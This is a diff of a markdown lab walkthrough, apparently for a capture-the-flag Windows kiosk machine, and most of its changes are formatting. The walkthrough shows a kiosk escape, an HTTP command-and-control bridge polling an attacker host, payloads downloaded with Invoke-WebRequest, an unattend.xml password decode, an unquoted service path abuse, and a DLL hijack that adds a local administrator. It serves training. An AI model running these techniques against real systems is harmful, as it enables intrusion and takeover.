@@ -1,4 +1,4 @@
-# HackSmarter Kiosk By Syntropy Security
+# Kiosk
 
 ## Executive Summary
 
@@ -31,9 +31,9 @@ echo "$LHOST"
 
 **Output (Kali):**
 
-<pre>
+```
 10.200.64.138
-</pre>
+```
 
 Run a single full-port TCP sweep to map every reachable service.
 
@@ -46,7 +46,7 @@ nmap --privileged -Pn -p- -T4 -oA loot/nmap_all 10.1.57.119
 
 **Output (Kali):**
 
-<pre>
+```
 Not shown: 65530 filtered tcp ports (no-response)
 PORT     STATE SERVICE
 80/tcp   open  http
@@ -54,13 +54,13 @@ PORT     STATE SERVICE
 3389/tcp open  ms-wbt-server
 5985/tcp open  wsman
 8443/tcp open  https-alt
-</pre>
+```
 
 `3389/tcp` (RDP) is our entry point into the VDI desktop, while `445/tcp` (SMB) has no accessible shares for `vdiuser`. `5985/tcp` (WinRM) gives us a direct remote management target once we escalate to an administrative account.
 
-![Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119](./screenshots/01-nmap-recon.png)
+![Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119](../.gitbook/assets/01-nmap-recon.png)
 
-*Kali: the full-port sweep shows 3389/tcp as the route into the DarkHaven VDI desktop.*
+_Kali: the full-port sweep shows 3389/tcp as the route into the DarkHaven VDI desktop._
 
 ## 2. Foothold: Kiosk Escape and the HTTP Bridge (Flag 1)
 
@@ -68,10 +68,10 @@ Connect to RDP with the lab account. FreeRDP tries to negotiate Kerberos first, 
 
 **Output (Kali, FreeRDP log before disabling Kerberos, trimmed):**
 
-<pre>
+```
 [ERROR][com.winpr.sspi.Kerberos] - [krb_log_context_encryption]: fn (Cannot find KDC for realm "LOCAL.INVALID" [-1765328230])
 [ERROR][com.winpr.sspi.Kerberos] - [krb5glue_get_init_creds]: krb5_init_creds_get (Cannot find KDC for realm "LOCAL.INVALID" [-1765328230])
-</pre>
+```
 
 Give FreeRDP a Kerberos config with no default realm and exclude Kerberos from the security package list. NTLM handles the logon.
 
@@ -84,14 +84,13 @@ KRB5_CONFIG=/tmp/nokrb5.conf xfreerdp3 -u vdiuser -p 'VDI@DH2024!' \
   /auth-pkg-list:!kerberos /v:10.1.57.119
 ```
 
-> [!TIP]
-> `KRB5_CONFIG` points the Kerberos library at an empty file, so there is no default realm to look up. `/auth-pkg-list:!kerberos` keeps the SSPI Kerberos package out of the authentication negotiation entirely. If your FreeRDP build still probes Kerberos, `+sec-nla` or the `!kerberos` exclusion is what gets NTLM to run.
+> \[!TIP] `KRB5_CONFIG` points the Kerberos library at an empty file, so there is no default realm to look up. `/auth-pkg-list:!kerberos` keeps the SSPI Kerberos package out of the authentication negotiation entirely. If your FreeRDP build still probes Kerberos, `+sec-nla` or the `!kerberos` exclusion is what gets NTLM to run.
 
 The session lands in the DarkHaven Workspace HTA. The interface presents a fake file browser, a few fake applications, and an "Open Network Document" field that accepts UNC and local paths. Local drives are not mapped, and the RDS policy denies `\\tsclient\share`.
 
-![DarkHaven Workspace HTA kiosk with the Open Network Document path field](./screenshots/02-kiosk-hta-lock.png)
+![DarkHaven Workspace HTA kiosk with the Open Network Document path field](../.gitbook/assets/02-kiosk-hta-lock.png)
 
-*Guest: the HTA kiosk blocks local drive access and offers only its own document path field.*
+_Guest: the HTA kiosk blocks local drive access and offers only its own document path field._
 
 ### Breaking out of the kiosk
 
@@ -99,7 +98,7 @@ The kiosk still uses native Windows UI components. Right-click the HTA surface, 
 
 **Output (Guest, cmd.exe launched from the Print dialog):**
 
-<pre>
+```
 C:\Windows\System32> whoami
 ec2amaz-0536lum\vdiuser
 
@@ -109,11 +108,11 @@ There are no entries in the list.
 
 C:\Windows\System32> echo %USERPROFILE%
 C:\Users\vdiuser
-</pre>
+```
 
-![Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE](./screenshots/03-printer-dialog-escape.png)
+![Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE](../.gitbook/assets/03-printer-dialog-escape.png)
 
-*Guest: the Print dialog address bar launches cmd.exe as vdiuser, while net use confirms there is no mapped drive to use for transfers.*
+_Guest: the Print dialog address bar launches cmd.exe as vdiuser, while net use confirms there is no mapped drive to use for transfers._
 
 The RDS session also drops often. During the first attempts the desktop disconnected while commands were still running, which makes one-shot shell tricks frustrating. We need a channel that survives a disconnect, accepts commands from Kali, and returns output without relying on a mapped drive.
 
@@ -121,8 +120,8 @@ The RDS session also drops often. During the first attempts the desktop disconne
 
 `share/c2.py` is a small Python HTTP server that binds `0.0.0.0:8080`. It serves static files from the `share/` directory and adds two endpoints:
 
-- `GET /cmd` returns the contents of `share/cmd.txt` and deletes it, or answers `204` when there is no pending command.
-- `POST /out` writes the request body to `share/out.txt` and creates `share/done.txt` as a completion marker.
+* `GET /cmd` returns the contents of `share/cmd.txt` and deletes it, or answers `204` when there is no pending command.
+* `POST /out` writes the request body to `share/out.txt` and creates `share/done.txt` as a completion marker.
 
 **Kali (write `share/c2.py`):**
 
@@ -237,19 +236,18 @@ bash loot/bridge.sh 'whoami & type C:\VDIData\flag1.txt'
 
 **Output (Kali, from `share/out.txt`; flag redacted):**
 
-<pre>
+```
 ec2amaz-0536lum\vdiuser
-&lt;FLAG_1_REDACTED&gt;
-</pre>
+<FLAG_1_REDACTED>
+```
 
-![HTTP bridge session on port 8080 returning the redacted Flag 1 from the target](./screenshots/04-http-bridge-flag1.png)
+![HTTP bridge session on port 8080 returning the redacted Flag 1 from the target](../.gitbook/assets/04-http-bridge-flag1.png)
 
-*Kali: the bridge returns the redacted Flag 1 after the poller delivers output from the vdiuser session.*
+_Kali: the bridge returns the redacted Flag 1 after the poller delivers output from the vdiuser session._
 
 **Flag 1:** `<FLAG_1_REDACTED>`
 
-> [!NOTE]
-> The bridge is deliberately simple. It does not need encryption or a fancy agent because this is a lab network and the value is reliability across RDP disconnects. In a real environment, plain HTTP polling every 700 milliseconds stands out immediately to network telemetry; the detection writeup covers exactly that traffic.
+> \[!NOTE] The bridge is deliberately simple. It does not need encryption or a fancy agent because this is a lab network and the value is reliability across RDP disconnects. In a real environment, plain HTTP polling every 700 milliseconds stands out immediately to network telemetry; the detection writeup covers exactly that traffic.
 
 ## 3. Panther's Answer File (Flag 2)
 
@@ -266,7 +264,7 @@ bash loot/bridge.sh 'powershell -NoP -c "Get-ChildItem C:\Windows\Panther -Force
 
 **Output (Kali, through the bridge, PowerShell listing and file read):**
 
-<pre>
+```
     Directory: C:\Windows\Panther
 
 
@@ -286,39 +284,39 @@ d-----        12/4/2023   3:22 PM                UnattendGC
 -a----         3/4/2026   4:11 AM          16640 setupinfo
 -a----         3/7/2026   9:39 PM           1302 unattend.xml
 
-&lt;?xml version="1.0" encoding="utf-8"?&gt;
-&lt;unattend xmlns="urn:schemas-microsoft-com:unattend"&gt;
-    &lt;settings pass="oobeSystem"&gt;
-        &lt;component name="Microsoft-Windows-Shell-Setup"
+<?xml version="1.0" encoding="utf-8"?>
+<unattend xmlns="urn:schemas-microsoft-com:unattend">
+    <settings pass="oobeSystem">
+        <component name="Microsoft-Windows-Shell-Setup"
             processorArchitecture="amd64"
             publicKeyToken="31bf3856ad364e35"
             language="neutral"
-            versionScope="nonSxS"&gt;
-            &lt;AutoLogon&gt;
-                &lt;Password&gt;
-                    &lt;Value&gt;UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==&lt;/Value&gt;
-                    &lt;PlainText&gt;false&lt;/PlainText&gt;
-                &lt;/Password&gt;
-                &lt;Enabled&gt;true&lt;/Enabled&gt;
-                &lt;Username&gt;svcuser&lt;/Username&gt;
-            &lt;/AutoLogon&gt;
-            &lt;UserAccounts&gt;
-                &lt;LocalAccounts&gt;
-                    &lt;LocalAccount wcm:action="add"&gt;
-                        &lt;Password&gt;
-                            &lt;Value&gt;UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==&lt;/Value&gt;
-                            &lt;PlainText&gt;false&lt;/PlainText&gt;
-                        &lt;/Password&gt;
-                        &lt;n&gt;svcuser&lt;/n&gt;
-                        &lt;Group&gt;Users&lt;/Group&gt;
-                        &lt;Description&gt;Darkhaven Kiosk Service Account&lt;/Description&gt;
-                    &lt;/LocalAccount&gt;
-                &lt;/LocalAccounts&gt;
-            &lt;/UserAccounts&gt;
-        &lt;/component&gt;
-    &lt;/settings&gt;
-&lt;/unattend&gt;
-</pre>
+            versionScope="nonSxS">
+            <AutoLogon>
+                <Password>
+                    <Value>UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==</Value>
+                    <PlainText>false</PlainText>
+                </Password>
+                <Enabled>true</Enabled>
+                <Username>svcuser</Username>
+            </AutoLogon>
+            <UserAccounts>
+                <LocalAccounts>
+                    <LocalAccount wcm:action="add">
+                        <Password>
+                            <Value>UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==</Value>
+                            <PlainText>false</PlainText>
+                        </Password>
+                        <n>svcuser</n>
+                        <Group>Users</Group>
+                        <Description>Darkhaven Kiosk Service Account</Description>
+                    </LocalAccount>
+                </LocalAccounts>
+            </UserAccounts>
+        </component>
+    </settings>
+</unattend>
+```
 
 `<PlainText>false</PlainText>` only means the XML stores the password encoded instead of clear text. The value is base64 of UTF-16LE text, which any local decoder handles.
 
@@ -330,9 +328,9 @@ echo 'UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==' | base64 -d | iconv -f UTF-16LE -t UTF-8
 
 **Output (Kali):**
 
-<pre>
+```
 Svc_DH!2024
-</pre>
+```
 
 That gives us `svcuser / Svc_DH!2024`. Validate the account over the session's logon protocols. `net user svcuser` shows the account is active and only belongs to `Users` and `Remote Desktop Users`. The `share/logon_test.ps1` helper in the session loops the Win32 `LogonUser` call across logon types 2 through 5 to check whether the password works for interactive, network, batch, and service logons without relying on an RDP reconnect.
 
@@ -345,7 +343,7 @@ bash loot/bridge.sh 'net user svcuser'
 
 **Output (Kali, trimmed):**
 
-<pre>
+```
 User name                    svcuser
 Full Name                    Darkhaven Kiosk Service Account
 Account active               Yes
@@ -353,7 +351,7 @@ Account active               Yes
 Local Group Memberships      *Remote Desktop Users *Users
 Global Group memberships     *None
 The command completed successfully.
-</pre>
+```
 
 `svcuser` owns Flag 2. The file sits on its desktop, and our bridge is still running as `vdiuser`.
 
@@ -366,23 +364,22 @@ bash loot/bridge.sh 'dir C:\Users\svcuser\Desktop & type C:\Users\svcuser\Deskto
 
 **Output (Kali, trimmed):**
 
-<pre>
+```
  Directory of C:\Users\svcuser\Desktop
 
 03/07/2026  09:40 PM                22 flag2.txt
                1 File(s)             22 bytes
 
 Access is denied.
-</pre>
+```
 
 The value belongs to this stage because `svcuser` is the account that owns Flag 2, but the current shell is still `vdiuser` and cannot read the file. It becomes readable later when the Administrator-context DLL runs in step 5 and copies it to `C:\Users\Public\flag2.txt`.
 
 **Flag 2:** `<FLAG_2_REDACTED>` (captured from `C:\Users\Public\flag2.txt` in step 5)
 
-> [!WARNING]
-> Application control and endpoint protections on DarkHaven block several common credential dumpers and in-memory privilege-escalation binaries. Several potato-style tools were refused with `Access is denied`. Keep the chain on signed built-in binaries where possible. The Panther answer file did not require a dumper at all.
+> \[!WARNING] Application control and endpoint protections on DarkHaven block several common credential dumpers and in-memory privilege-escalation binaries. Several potato-style tools were refused with `Access is denied`. Keep the chain on signed built-in binaries where possible. The Panther answer file did not require a dumper at all.
 
-## 4. Unquoted Service Path to dh_admin (Flag 3)
+## 4. Unquoted Service Path to dh\_admin (Flag 3)
 
 With the service account credential in hand, inspect the non-Windows services. `DH_KioskMonitor` uses an unquoted path that contains spaces and runs under the service account `.\dh_admin`.
 
@@ -395,7 +392,7 @@ bash loot/bridge.sh 'reg query "HKLM\SYSTEM\CurrentControlSet\Services\DH_KioskM
 
 **Output (Kali):**
 
-<pre>
+```
 HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\DH_KioskMonitor
     Type    REG_DWORD    0x10
     Start    REG_DWORD    0x2
@@ -403,7 +400,7 @@ HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\DH_KioskMonitor
     ImagePath    REG_EXPAND_SZ    C:\Program Files\Darkhaven Kiosk Services\DH Monitor Service\monitor.exe
     DisplayName    REG_SZ    Darkhaven Kiosk Monitor
     ObjectName    REG_SZ    .\dh_admin
-</pre>
+```
 
 `Start = 0x2` means Automatic. The important detail is the unquoted `ImagePath`. When the Service Control Manager starts an unquoted path, it tries the space-delimited prefixes in order with `.exe` appended. For this path the first viable candidates are `C:\Program.exe`, then `C:\Program Files\Darkhaven.exe`, then deeper prefixes ending in the real `monitor.exe`. If an attacker can write to any earlier prefix, the service runs the attacker's binary under its configured identity.
 
@@ -418,7 +415,7 @@ bash loot/bridge.sh 'icacls "C:\Program Files\Darkhaven Kiosk Services"'
 
 **Output (Kali):**
 
-<pre>
+```
 C:\Program Files\Darkhaven Kiosk Services EC2AMAZ-0536LUM\vdiuser:(OI)(CI)(DENY)(W)
                                           EC2AMAZ-0536LUM\vdiuser:(OI)(CI)(DENY)(W)
                                           EC2AMAZ-0536LUM\vdiuser:(OI)(CI)(DENY)(W)
@@ -443,13 +440,13 @@ C:\Program Files\Darkhaven Kiosk Services EC2AMAZ-0536LUM\vdiuser:(OI)(CI)(DENY)
                                           APPLICATION PACKAGE AUTHORITY\ALL RESTRICTED APPLICATION PACKAGES:(I)(OI)(CI)(IO)(GR,GE)
 
 Successfully processed 1 files; Failed processing 0 files
-</pre>
+```
 
 Service-control attempts from the unprivileged session fail before the helper is used. `loot/p3_service.txt` records the SCM refusing a direct open, and `loot/p3_svc_details.txt` records `System error 5` for a start attempt. The probes did not preserve the exact command line, so only the raw results are shown.
 
 **Output (Kali, service-control probes, trimmed):**
 
-<pre>
+```
 ==SVCSTART_TEST==
 [SC] StartService: OpenService FAILED 5:
 
@@ -459,20 +456,20 @@ Access is denied.
 System error 5 has occurred.
 
 Access is denied.
-</pre>
+```
 
 Shutting down or rebooting the guest to force a service start is also closed. The standard token carries only two privileges, and `SeShutdownPrivilege` is not one of them.
 
 **Output (Guest, `whoami /priv` for the vdiuser session):**
 
-<pre>
+```
 PRIVILEGES INFORMATION
 ----------------------
 Privilege Name                Description                    State   
 ============================= ============================== ========
 SeChangeNotifyPrivilege       Bypass traverse checking       Enabled 
 SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
-</pre>
+```
 
 We have the `svcuser` password and can control the service as that identity. PowerShell `Start-Process -Credential` failed with `SPAWN_ERR: Access is denied` in this session, so we used a tiny compiled helper instead. The helper calls `LogonUserA` for `svcuser`, impersonates the token, opens `DH_KioskMonitor` with `SERVICE_STOP|SERVICE_START`, stops it with `ControlService`, starts it with `StartServiceA`, and closes the token and service handles.
 
@@ -558,10 +555,10 @@ file share/svcdo.exe share/Darkhaven.exe
 
 **Output (Kali):**
 
-<pre>
+```
 share/svcdo.exe: PE32+ executable for MS Windows 5.02 (console), x86-64, 18 sections
 share/Darkhaven.exe: PE32+ executable for MS Windows 5.02 (console), x86-64 (stripped to external PDB), 9 sections
-</pre>
+```
 
 The batch that `Darkhaven.exe` runs is `share/dh_run.bat`. When the service executes it as `dh_admin`, it copies Flag 3 from `C:\Users\dh_admin\Desktop\flag3.txt` to `C:\Users\Public\flag3.txt` and, if `C:\Users\Public\dhlog.dll` is present, copies that DLL into `C:\DarkhavenTools\logs\dhlog.dll`. Without the DLL in place during step 4, the DLL copy is skipped and the batch only captures Flag 3.
 
@@ -594,17 +591,17 @@ bash loot/bridge.sh "powershell -NoP -c \"Invoke-WebRequest -UseBasicParsing htt
 
 **Output (Guest, staged executable, from our original engagement record in `loot/p3_stage.txt`):**
 
-<pre>
+```
  Directory of C:\Program Files
 
 12/22/2026  08:31 PM            14,848 Darkhaven.exe
                1 File(s)         14,848 bytes
                0 Dir(s)   8,783,568,896 bytes free
-</pre>
+```
 
-![DH_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details](./screenshots/05-service-and-acl-enum.png)
+![DH\_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details](../.gitbook/assets/05-service-and-acl-enum.png)
 
-*Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users.*
+_Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users._
 
 Run the helper with the credential decoded from Panther. It writes its trace to `C:\Users\Public\svc_out.txt`, and the service restart launches `Darkhaven.exe` as `dh_admin`.
 
@@ -628,9 +625,9 @@ bash loot/bridge.sh 'type C:\Users\Public\flag3.txt'
 
 **Output (Kali; flag redacted):**
 
-<pre>
-&lt;FLAG_3_REDACTED&gt;
-</pre>
+```
+<FLAG_3_REDACTED>
+```
 
 **Flag 3:** `<FLAG_3_REDACTED>`
 
@@ -642,19 +639,19 @@ Our original engagement record in `loot/p3_stage.txt` preserves the earlier POST
 
 **Output (Kali, through the bridge):**
 
-<pre>
+```
 cmd : C:\DarkhavenTools\logs: Access is denied.
-</pre>
+```
 
 **Output (Guest, `DarkhavenHealthCheck.exe` started from the unprivileged session):**
 
-<pre>
+```
 Unhandled Exception: System.UnauthorizedAccessException: Access to the path 'C:\DarkhavenTools\logs\healthcheck.log' is denied.
    at System.IO.__Error.WinIOError(Int32 errorCode, String maybeFullPath)
    at System.IO.FileStream..ctor(String path, FileMode mode, FileAccess access, ...)
    at System.IO.File.InternalAppendAllText(String path, String contents, Encoding encoding)
    at DarkhavenHealthCheck.Main()
-</pre>
+```
 
 The binary is `C:\DarkhavenTools\DarkhavenHealthCheck.exe`, 5,120 bytes. Inspecting it in place with PowerShell Unicode string matching shows the log path and the DLL it loads. Import metadata in the assembly includes `LoadLibraryA` from `kernel32.dll`, and the matched strings identify `dhlog.dll` as the plugin.
 
@@ -667,13 +664,13 @@ bash loot/bridge.sh 'powershell -NoP -c "Select-String -Path C:\DarkhavenTools\D
 
 **Output (Kali):**
 
-<pre>
+```
 C:\DarkhavenTools\logs
 healthcheck.log
 dhlog.dll
 ] Checking for plugin: 
 ] Loading plugin: 
-</pre>
+```
 
 The lab task `DarkhavenHealthCheck` runs this binary as `Administrator` every 60 seconds. The task can write to `C:\DarkhavenTools\logs` and it calls `LoadLibraryA` on `dhlog.dll` in that directory. Because `dh_admin` can write the DLL there, we control what the Administrator-context task loads.
 
@@ -761,15 +758,15 @@ file share/dhlog.dll
 
 **Output (Kali):**
 
-<pre>
+```
 share/dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
-</pre>
+```
 
 `PE32+` is the 64-bit PE format (the plus sign is not cosmetic). The health-check binary's PE header says PE32 and Mono/.Net, but its strings import `LoadLibraryA` and the x64 DLL loaded successfully into the task process. Matching the process that calls `LoadLibraryA` matters for a plugin hijack; a 32-bit DLL will not load into a 64-bit process.
 
-![Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success](./screenshots/06-x64-dll-hijack.png)
+![Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success](../.gitbook/assets/06-x64-dll-hijack.png)
 
-*Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds.*
+_Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds._
 
 Stage the DLL as `vdiuser`, then re-run `svcdo.exe` so the service-launched batch copies it into `C:\DarkhavenTools\logs\dhlog.dll` as `dh_admin`.
 
@@ -794,7 +791,7 @@ bash loot/bridge.sh 'type C:\Users\Public\dll_marker.txt'
 
 **Output (Kali; marker written by the Administrator-context DLL):**
 
-<pre>
+```
 Administrator
 try0 NetUserAdd=0
 used_pw_index=0
@@ -802,7 +799,7 @@ addAdmins=0
 addRMU=0
 addRDU=0
 DONE
-</pre>
+```
 
 `Administrator` is the marker written by `GetUserNameA` inside the loaded DLL. `NetUserAdd=0` is `NERR_Success`, and the three group-add calls returned `0`. The account now belongs to `Administrators`, `Remote Management Users`, and `Remote Desktop Users`. `share/out.txt` holds the same marker lines and the account check that followed.
 
@@ -817,7 +814,7 @@ bash loot/bridge.sh 'net user Syntropy'
 
 **Output (Kali, trimmed):**
 
-<pre>
+```
 User name                    Syntropy
 Account active               Yes
 
@@ -825,7 +822,7 @@ Local Group Memberships      *Administrators       *Remote Desktop Users
                              *Remote Management Use
 Global Group memberships     *None                 
 The command completed successfully.
-</pre>
+```
 
 The same `DllMain` copies Flag 2, Flag 3, and Flag 4 to `C:\Users\Public\`. Read the Flag 2 and Flag 4 copies from the original `vdiuser` bridge.
 
@@ -838,9 +835,9 @@ bash loot/bridge.sh 'type C:\Users\Public\flag2.txt'
 
 **Output (Kali; flag redacted):**
 
-<pre>
-&lt;FLAG_2_REDACTED&gt;
-</pre>
+```
+<FLAG_2_REDACTED>
+```
 
 This is the Flag 2 value from step 3, now readable without the `svcuser` context.
 
@@ -853,9 +850,9 @@ bash loot/bridge.sh 'type C:\Users\Public\flag4.txt'
 
 **Output (Kali; flag redacted):**
 
-<pre>
-&lt;FLAG_4_REDACTED&gt;
-</pre>
+```
+<FLAG_4_REDACTED>
+```
 
 **Flag 4:** `<FLAG_4_REDACTED>`
 
@@ -871,7 +868,7 @@ nxc winrm 10.1.57.119 -u Syntropy -p '5yntropy4DaWin!' -x 'whoami & hostname & n
 
 **Output (Kali):**
 
-<pre>
+```
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  [*] Windows 10 / Server 2019 Build 17763 (name:EC2AMAZ-0536LUM) (domain:EC2AMAZ-0536LUM) 
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  [+] EC2AMAZ-0536LUM\Syntropy:5yntropy4DaWin! (Pwn3d!)
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  [+] Executed command (shell type: cmd)
@@ -886,29 +883,14 @@ WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  ---------------
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  Administrator
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  Syntropy
 WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  The command completed successfully.
-</pre>
+```
 
-![nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM](./screenshots/07-winrm-admin-proof.png)
+![nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM](../.gitbook/assets/07-winrm-admin-proof.png)
 
-*Kali: nxc confirms the new local admin over WinRM with (Pwn3d!) and lists Syntropy in Administrators.*
+_Kali: nxc confirms the new local admin over WinRM with (Pwn3d!) and lists Syntropy in Administrators._
 
-> [!IMPORTANT]
-> The single quotes around the password and `-x` command are required on Kali. The password contains `!`, and the command contains `&`. Double quotes let the local shell expand or background parts of the command before `nxc` ever sees it. Keep both arguments single-quoted, and avoid pasting the command through a shell that performs history expansion inside single quotes.
+> \[!IMPORTANT] The single quotes around the password and `-x` command are required on Kali. The password contains `!`, and the command contains `&`. Double quotes let the local shell expand or background parts of the command before `nxc` ever sees it. Keep both arguments single-quoted, and avoid pasting the command through a shell that performs history expansion inside single quotes.
 
-<!--
-## 6. Defensive Takeaways
+***
 
-| Weakness | Mitigation |
-|---|---|
-| HTA kiosk leaves the native Print dialog reachable; the dialog address bar launches `cmd.exe` as `vdiuser` | Allow-list the kiosk as a single locked-down application, remove or disable print and help dialogs, and block `mshta.exe` or restrict it with WDAC/AppLocker on VDI images |
-| RDS blocks drive redirection, but the host allows arbitrary outbound HTTP to the VPN on port 8080 | Filter VDI egress to approved destinations and ports, and alert on regular small HTTP polling to external hosts |
-| `unattend.xml` survives in `C:\Windows\Panther\` with the `svcuser` password encoded as base64 UTF-16LE | Remove answer files from the gold image, protect Panther with ACLs/FIM, and consider any password shipped in an unattend file compromised |
-| `DH_KioskMonitor` uses an unquoted `ImagePath` and runs as `dh_admin` | Quote every service path, audit unquoted paths, and never grant service accounts write access to directories on their own service path or to the root of `Program Files` |
-| `C:\DarkhavenTools` is writable by `BUILTIN\Users`, and the Administrator scheduled task loads `dhlog.dll` from `C:\DarkhavenTools\logs` | Remove user write access from task and tool directories, load plugins only from administrator-only paths with signature checks, and use a least-privilege task identity |
-| Local password policy only rejects passwords containing the account name verbatim | Enforce stronger complexity and breached-password checks, and test policy behavior with leet and case substitutions |
-| DLL creates a local admin and adds it to Administrators, Remote Management Users, and Remote Desktop Users in one burst | Alert on 4720/4732/4728 events from non-interactive contexts, baseline privileged groups, and monitor WinRM logons from newly created accounts |
--->
-
----
-
-*Syntropy Security Field Manual*
+_Syntropy Security Field Manual_
